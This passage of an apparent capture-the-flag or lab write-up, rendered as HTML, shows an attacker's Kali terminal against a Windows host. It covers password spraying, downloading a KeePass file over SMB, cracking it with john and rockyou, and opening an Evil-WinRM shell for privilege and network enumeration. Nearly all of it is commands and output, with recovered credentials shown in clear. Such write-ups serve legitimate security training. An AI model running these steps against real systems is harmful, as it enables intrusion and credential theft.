+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> jen.daya:MegaCorp2026! GUEST  SMB: mapped to Guest, supplied password not verified
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> alvin.glein:MegaCorp2026! GUEST  SMB: mapped to Guest, supplied password not verified
+</span></span><span style="display:flex;"><span>  Validating credentials ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 0:00:09
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Verified credential capabilities
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>10.1.51.98 · tim.torner:MegaCorp2026! · <span style="color:#ae81ff">4</span> protocols
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> WMI    AUTH     identity command returned no verifiable output
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">[</span>+<span style="color:#f92672">]</span> SMB    READ     HR<span style="color:#f92672">[</span>READ<span style="color:#f92672">]</span>, IT<span style="color:#f92672">[</span>READ<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>      ↳ name<span style="color:#f92672">=</span>WIN-0MTGMLVOBBO · domain<span style="color:#f92672">=</span>WIN-0MTGMLVOBBO · signing<span style="color:#f92672">=</span>False · SMBv1<span style="color:#f92672">=</span>None
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> RDP    AUTH     auth ok
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">[</span>-<span style="color:#f92672">]</span> WINRM  NO       WinRM access rejected <span style="color:#f92672">(</span>authentication or authorization<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>10.1.51.98 · jose.castillo:MegaCorp2026! · <span style="color:#ae81ff">4</span> protocols
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> WMI    AUTH     identity command returned no verifiable output
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">[</span>+<span style="color:#f92672">]</span> SMB    READ     HR<span style="color:#f92672">[</span>READ<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>      ↳ name<span style="color:#f92672">=</span>WIN-0MTGMLVOBBO · domain<span style="color:#f92672">=</span>WIN-0MTGMLVOBBO · signing<span style="color:#f92672">=</span>False · SMBv1<span style="color:#f92672">=</span>None
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> RDP    AUTH     auth ok
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">[</span>-<span style="color:#f92672">]</span> WINRM  NO       WinRM access rejected <span style="color:#f92672">(</span>authentication or authorization<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Credential pairs: <span style="color:#ae81ff">6</span> · verified: <span style="color:#ae81ff">2</span> · failed: <span style="color:#ae81ff">1</span> · guest: <span style="color:#ae81ff">3</span> · errors: <span style="color:#ae81ff">0</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>┌──<span style="color:#f92672">(</span>k㉿kali<span style="color:#f92672">)</span>-<span style="color:#f92672">[</span>~<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└─
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>┌──<span style="color:#f92672">(</span>k㉿kali<span style="color:#f92672">)</span>-<span style="color:#f92672">[</span>~<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└─ mkdir newhire
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>┌──<span style="color:#f92672">(</span>k㉿kali<span style="color:#f92672">)</span>-<span style="color:#f92672">[</span>~<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└─ cd newhire
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>┌──<span style="color:#f92672">(</span>k㉿kali<span style="color:#f92672">)</span>-<span style="color:#f92672">[</span>~/newhire<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└─ impacket-smbclient WIN-0MTGMLVOBBO/tim.torner:<span style="color:#e6db74">&#39;MegaCorp2026!&#39;</span>@10.1.51.98
+</span></span><span style="display:flex;"><span>Impacket v0.14.0.dev0 - Copyright Fortra, LLC and its affiliated companies
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Type help <span style="color:#66d9ef">for</span> list of commands
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># use IT</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># ls</span>
+</span></span><span style="display:flex;"><span>drw-rw-rw-          <span style="color:#ae81ff">0</span>  Thu May <span style="color:#ae81ff">21</span> 20:24:31 <span style="color:#ae81ff">2026</span> .
+</span></span><span style="display:flex;"><span>drw-rw-rw-          <span style="color:#ae81ff">0</span>  Sun Aug <span style="color:#ae81ff">30</span> 22:26:19 <span style="color:#ae81ff">2026</span> ..
+</span></span><span style="display:flex;"><span>-rw-rw-rw-    <span style="color:#ae81ff">2659594</span>  Thu May <span style="color:#ae81ff">21</span> 20:03:10 <span style="color:#ae81ff">2026</span> cisco_b_install-guide.pdf
+</span></span><span style="display:flex;"><span>-rw-rw-rw-       <span style="color:#ae81ff">1996</span>  Thu May <span style="color:#ae81ff">21</span> 20:45:56 <span style="color:#ae81ff">2026</span> Database.kdb
+</span></span><span style="display:flex;"><span>-rw-rw-rw-     <span style="color:#ae81ff">450593</span>  Thu May <span style="color:#ae81ff">21</span> 20:03:10 <span style="color:#ae81ff">2026</span> Exchange_migration.pdf
+</span></span><span style="display:flex;"><span>-rw-rw-rw-     <span style="color:#ae81ff">833472</span>  Wed Apr <span style="color:#ae81ff">12</span> 02:16:07 <span style="color:#ae81ff">2023</span> PsExec64.exe
+</span></span><span style="display:flex;"><span>-rw-rw-rw-    <span style="color:#ae81ff">1483040</span>  Wed Dec <span style="color:#ae81ff">13</span> 17:04:34 <span style="color:#ae81ff">2023</span> putty.exe
+</span></span><span style="display:flex;"><span>-rw-rw-rw-    <span style="color:#ae81ff">1202680</span>  Sat Dec <span style="color:#ae81ff">22</span> 03:27:27 <span style="color:#ae81ff">2018</span> readerdc_es_xa_crd_install.exe
+</span></span><span style="display:flex;"><span>-rw-rw-rw-      <span style="color:#ae81ff">90831</span>  Thu May <span style="color:#ae81ff">21</span> 20:03:10 <span style="color:#ae81ff">2026</span> Service proposal.pdf
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># mget *</span>
+</span></span><span style="display:flex;"><span><span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> Downloading cisco_b_install-guide.pdf
+</span></span><span style="display:flex;"><span><span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> Downloading Database.kdb
+</span></span><span style="display:flex;"><span><span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> Downloading Exchange_migration.pdf
+</span></span><span style="display:flex;"><span><span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> Downloading PsExec64.exe
+</span></span><span style="display:flex;"><span><span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> Downloading putty.exe
+</span></span><span style="display:flex;"><span><span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> Downloading readerdc_es_xa_crd_install.exe
+</span></span><span style="display:flex;"><span><span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> Downloading Service proposal.pdf
+</span></span><span style="display:flex;"><span><span style="color:#75715e">#</span>
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>┌──<span style="color:#f92672">(</span>k㉿kali<span style="color:#f92672">)</span>-<span style="color:#f92672">[</span>~/newhire<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└─ keepass2john Database.kdb &gt; database.hash
+</span></span><span style="display:flex;"><span>Inlining Database.kdb
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>┌──<span style="color:#f92672">(</span>k㉿kali<span style="color:#f92672">)</span>-<span style="color:#f92672">[</span>~/newhire<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└─ ls
+</span></span><span style="display:flex;"><span> cisco_b_install-guide.pdf   Database.kdb             PsExec64.exe   readerdc_es_xa_crd_install.exe
+</span></span><span style="display:flex;"><span> database.hash               Exchange_migration.pdf   putty.exe     <span style="color:#e6db74">&#39;Service proposal.pdf&#39;</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>┌──<span style="color:#f92672">(</span>k㉿kali<span style="color:#f92672">)</span>-<span style="color:#f92672">[</span>~/newhire<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└─ john --wordlist<span style="color:#f92672">=</span>/usr/share/wordlists/rockyou.txt database.hash
+</span></span><span style="display:flex;"><span>Using default input encoding: UTF-8
+</span></span><span style="display:flex;"><span>Loaded <span style="color:#ae81ff">1</span> password hash <span style="color:#f92672">(</span>KeePass <span style="color:#f92672">[</span>SHA256 AES 32/64<span style="color:#f92672">])</span>
+</span></span><span style="display:flex;"><span>Cost <span style="color:#ae81ff">1</span> <span style="color:#f92672">(</span>iteration count<span style="color:#f92672">)</span> is <span style="color:#ae81ff">600000</span> <span style="color:#66d9ef">for</span> all loaded hashes
+</span></span><span style="display:flex;"><span>Cost <span style="color:#ae81ff">2</span> <span style="color:#f92672">(</span>version<span style="color:#f92672">)</span> is <span style="color:#ae81ff">1</span> <span style="color:#66d9ef">for</span> all loaded hashes
+</span></span><span style="display:flex;"><span>Cost <span style="color:#ae81ff">3</span> <span style="color:#f92672">(</span>algorithm <span style="color:#f92672">[</span>0<span style="color:#f92672">=</span>AES 1<span style="color:#f92672">=</span>TwoFish 2<span style="color:#f92672">=</span>ChaCha<span style="color:#f92672">])</span> is <span style="color:#ae81ff">0</span> <span style="color:#66d9ef">for</span> all loaded hashes
+</span></span><span style="display:flex;"><span>Will run <span style="color:#ae81ff">12</span> OpenMP threads
+</span></span><span style="display:flex;"><span>Press <span style="color:#e6db74">&#39;q&#39;</span> or Ctrl-C to abort, almost any other key <span style="color:#66d9ef">for</span> status
+</span></span><span style="display:flex;"><span>princess         <span style="color:#f92672">(</span>Database.kdb<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>1g 0:00:00:00 DONE <span style="color:#f92672">(</span>2026-12-08 12:00<span style="color:#f92672">)</span> 1.162g/s 55.81p/s 55.81c/s 55.81C/s 123456..1234567890
+</span></span><span style="display:flex;"><span>Use the <span style="color:#e6db74">&#34;--show&#34;</span> option to display all of the cracked passwords reliably
+</span></span><span style="display:flex;"><span>Session completed.
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>┌──<span style="color:#f92672">(</span>k㉿kali<span style="color:#f92672">)</span>-<span style="color:#f92672">[</span>~/newhire<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└─
+</span></span></code></pre></div><p><img src="/blog/images/blog-ul-meu/static/Pasted%20image%2020261208120900.png" alt="">
+</p>
+<p><img src="/blog/images/blog-ul-meu/static/Pasted%20image%2020261208120922.png" alt="">
+</p>
+<p>Fred Green : 7ERRI9Q0YEfvJYF</p>
+<pre tabindex="0"><code>┌──(k㉿kali)-[~/newhire]
+└─  nxs $IP -u &#39;fred.green&#39; -p &#39;7ERRI9Q0YEfvJYF&#39;
+
+nxs v0.4.7 10.1.51.98 · probe: 0/10 ports open · none
+
+
+10.1.51.98 · fred.green:7ERRI9Q0YEfvJYF · 0 protocols
+
+  Scanning protocols ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 100% 0:00:00 · 0:00:00
+
+┌──(k㉿kali)-[~/newhire]
+└─
+</code></pre><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>┌──<span style="color:#f92672">(</span>k㉿kali<span style="color:#f92672">)</span>-<span style="color:#f92672">[</span>~/newhire<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└─  nxs $IP -u <span style="color:#e6db74">&#39;fred.green&#39;</span> -p <span style="color:#e6db74">&#39;7ERRI9Q0YEfvJYF&#39;</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>nxs v0.4.7 10.1.51.98 · probe: 0/10 ports open · none
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>10.1.51.98 · fred.green:7ERRI9Q0YEfvJYF · <span style="color:#ae81ff">0</span> protocols
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>  Scanning protocols ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 100% 0:00:00 · 0:00:00
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>┌──<span style="color:#f92672">(</span>k㉿kali<span style="color:#f92672">)</span>-<span style="color:#f92672">[</span>~/newhire<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└─  nxs $IP -u <span style="color:#e6db74">&#39;fred.green&#39;</span> -p <span style="color:#e6db74">&#39;7ERRI9Q0YEfvJYF&#39;</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>nxs v0.4.7 10.1.51.98 · probe: 4/10 ports open · WMI, SMB, RDP, WINRM
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>10.1.51.98 · fred.green:7ERRI9Q0YEfvJYF · <span style="color:#ae81ff">4</span> protocols
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> WMI    AUTH     identity command returned no verifiable output
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">[</span>+<span style="color:#f92672">]</span> SMB    WRITE    HR<span style="color:#f92672">[</span>READ<span style="color:#f92672">]</span>, IT<span style="color:#f92672">[</span>READ+WRITE<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>      ↳ name<span style="color:#f92672">=</span>WIN-0MTGMLVOBBO · domain<span style="color:#f92672">=</span>WIN-0MTGMLVOBBO · signing<span style="color:#f92672">=</span>False · SMBv1<span style="color:#f92672">=</span>None
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> RDP    AUTH     auth ok
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">[</span>+<span style="color:#f92672">]</span> WINRM  EXEC     whoami: win-0mtgmlvobbo<span style="color:#ae81ff">\f</span>red.green
+</span></span><span style="display:flex;"><span>      ↳ PS&gt; whoami
+</span></span><span style="display:flex;"><span>      ↳ win-0mtgmlvobbo<span style="color:#ae81ff">\f</span>red.green
+</span></span><span style="display:flex;"><span>  Scanning protocols ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 100% 0:00:34 · 0:00:00
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span><span style="color:#960050;background-color:#1e0010">┌──</span>(k<span style="color:#960050;background-color:#1e0010">㉿</span>kali)-[~/newhire]
+</span></span><span style="display:flex;"><span><span style="color:#960050;background-color:#1e0010">└─</span> evil-winrm -i $IP -u fred.green -p <span style="color:#e6db74">&#39;7ERRI9Q0YEfvJYF&#39;</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Evil-WinRM shell v3.9
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Warning<span style="color:#960050;background-color:#1e0010">:</span> Remote path completions is disabled due to ruby limitation<span style="color:#960050;background-color:#1e0010">:</span> undefined method `quoting_detection_proc<span style="color:#e6db74">&#39; for module Reline
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">Data: For more information, check Evil-WinRM GitHub: https://github.com/Hackplayers/evil-winrm#Remote-path-completion
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">Info: Establishing connection to remote endpoint
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">*Evil-WinRM* PS C:\Users\fred.green\Documents&gt; whoami
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">win-0mtgmlvobbo\fred.green
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">*Evil-WinRM* PS C:\Users\fred.green\Documents&gt; whomi /prov
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">The term &#39;</span>whomi<span style="color:#e6db74">&#39; is not recognized as the name of a cmdlet, function, script file, or operable program. Check the spelling of the name, or if a path was included, verify that the path is correct and try again.
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">At line:1 char:1
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">+ whomi /prov
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">+ ~~~~~
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">    + CategoryInfo          : ObjectNotFound: (whomi:String) [], CommandNotFoundException
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">    + FullyQualifiedErrorId : CommandNotFoundException
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">*Evil-WinRM* PS C:\Users\fred.green\Documents&gt; whomi /priv
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">The term &#39;</span>whomi<span style="color:#960050;background-color:#1e0010">&#39;</span> is not recognized as the name of a cmdlet, function, script file, or operable program. Check the spelling of the name, or <span style="color:#66d9ef">if</span> a path was included, verify that the path is correct and <span style="color:#66d9ef">try</span> again.
+</span></span><span style="display:flex;"><span>At line<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">1</span> char<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">1</span>
+</span></span><span style="display:flex;"><span>+ whomi /priv
+</span></span><span style="display:flex;"><span>+ ~~~~~
+</span></span><span style="display:flex;"><span>    + CategoryInfo          <span style="color:#960050;background-color:#1e0010">:</span> ObjectNotFound<span style="color:#960050;background-color:#1e0010">:</span> (whomi<span style="color:#960050;background-color:#1e0010">:</span>String) [], CommandNotFoundException
+</span></span><span style="display:flex;"><span>    + FullyQualifiedErrorId <span style="color:#960050;background-color:#1e0010">:</span> CommandNotFoundException
+</span></span><span style="display:flex;"><span>*Evil-WinRM* PS C:\Users\fred.green\Documents&gt; whoami /priv
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>PRIVILEGES INFORMATION
+</span></span><span style="display:flex;"><span>----------------------
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Privilege Name                Description                    State
+</span></span><span style="display:flex;"><span>============================= ============================== =======
+</span></span><span style="display:flex;"><span>SeChangeNotifyPrivilege       Bypass traverse checking       Enabled
+</span></span><span style="display:flex;"><span>SeIncreaseWorkingSetPrivilege Increase a <span style="color:#66d9ef">process</span> working set Enabled
+</span></span><span style="display:flex;"><span>*Evil-WinRM* PS C:\Users\fred.green\Documents&gt; netstat -ano
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Active Connections
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>  Proto  Local Address          Foreign Address        State           PID
+</span></span><span style="display:flex;"><span>  TCP    <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">135</span>            <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">0</span>              LISTENING       <span style="color:#ae81ff">912</span>
+</span></span><span style="display:flex;"><span>  TCP    <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">445</span>            <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">0</span>              LISTENING       <span style="color:#ae81ff">4</span>
+</span></span><span style="display:flex;"><span>  TCP    <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">1433</span>           <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">0</span>              LISTENING       <span style="color:#ae81ff">3920</span>
+</span></span><span style="display:flex;"><span>  TCP    <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">3389</span>           <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">0</span>              LISTENING       <span style="color:#ae81ff">460</span>
+</span></span><span style="display:flex;"><span>  TCP    <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">5985</span>           <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">0</span>              LISTENING       <span style="color:#ae81ff">4</span>
+</span></span><span style="display:flex;"><span>  TCP    <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">47001</span>          <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">0</span>              LISTENING       <span style="color:#ae81ff">4</span>
+</span></span><span style="display:flex;"><span>  TCP    <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">49664</span>          <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">0</span>              LISTENING       <span style="color:#ae81ff">696</span>
+</span></span><span style="display:flex;"><span>  TCP    <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">49665</span>          <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">0</span>              LISTENING       <span style="color:#ae81ff">600</span>
+</span></span><span style="display:flex;"><span>  TCP    <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">49666</span>          <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">0</span>              LISTENING       <span style="color:#ae81ff">1144</span>
+</span></span><span style="display:flex;"><span>  TCP    <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">49667</span>          <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">0</span>              LISTENING       <span style="color:#ae81ff">1608</span>
+</span></span><span style="display:flex;"><span>  TCP    <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">49668</span>          <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">0</span>              LISTENING       <span style="color:#ae81ff">2124</span>
+</span></span><span style="display:flex;"><span>  TCP    <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">49669</span>          <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">0</span>              LISTENING       <span style="color:#ae81ff">2372</span>
+</span></span><span style="display:flex;"><span>  TCP    <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">49689</span>          <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">0</span>              LISTENING       <span style="color:#ae81ff">3920</span>
+</span></span><span style="display:flex;"><span>  TCP    <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">49699</span>          <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">0</span>              LISTENING       <span style="color:#ae81ff">672</span>
+</span></span><span style="display:flex;"><span>  TCP    <span style="color:#ae81ff">10.1</span>.51.<span style="color:#ae81ff">98</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">139</span>         <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">0</span>              LISTENING       <span style="color:#ae81ff">4</span>
+</span></span><span style="display:flex;"><span>  TCP    <span style="color:#ae81ff">10.1</span>.51.<span style="color:#ae81ff">98</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">5985</span>        <span style="color:#ae81ff">10.0</span>.0.<span style="color:#ae81ff">247</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">35734</span>       TIME_WAIT       <span style="color:#ae81ff">0</span>
+</span></span><span style="display:flex;"><span>  TCP    <span style="color:#ae81ff">10.1</span>.51.<span style="color:#ae81ff">98</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">5985</span>        <span style="color:#ae81ff">10.0</span>.0.<span style="color:#ae81ff">247</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">42100</span>       TIME_WAIT       <span style="color:#ae81ff">0</span>
+</span></span><span style="display:flex;"><span>  TCP    <span style="color:#ae81ff">10.1</span>.51.<span style="color:#ae81ff">98</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">5985</span>        <span style="color:#ae81ff">10.0</span>.0.<span style="color:#ae81ff">247</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">42104</span>       ESTABLISHED     <span style="color:#ae81ff">4</span>
+</span></span><span style="display:flex;"><span>  TCP    <span style="color:#ae81ff">10.1</span>.51.<span style="color:#ae81ff">98</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">5985</span>        <span style="color:#ae81ff">10.0</span>.0.<span style="color:#ae81ff">247</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">43942</span>       TIME_WAIT       <span style="color:#ae81ff">0</span>
+</span></span><span style="display:flex;"><span>  TCP    <span style="color:#ae81ff">10.1</span>.51.<span style="color:#ae81ff">98</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">50009</span>       <span style="color:#ae81ff">2.18</span>.67.<span style="color:#ae81ff">15</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">80</span>          SYN_SENT        <span style="color:#ae81ff">2468</span>
+</span></span><span style="display:flex;"><span>  TCP    [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">135</span>               [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">0</span>                 LISTENING       <span style="color:#ae81ff">912</span>
+</span></span><span style="display:flex;"><span>  TCP    [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">445</span>               [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">0</span>                 LISTENING       <span style="color:#ae81ff">4</span>
+</span></span><span style="display:flex;"><span>  TCP    [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">1433</span>              [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">0</span>                 LISTENING       <span style="color:#ae81ff">3920</span>
+</span></span><span style="display:flex;"><span>  TCP    [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">3389</span>              [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">0</span>                 LISTENING       <span style="color:#ae81ff">460</span>
+</span></span><span style="display:flex;"><span>  TCP    [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">5985</span>              [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">0</span>                 LISTENING       <span style="color:#ae81ff">4</span>
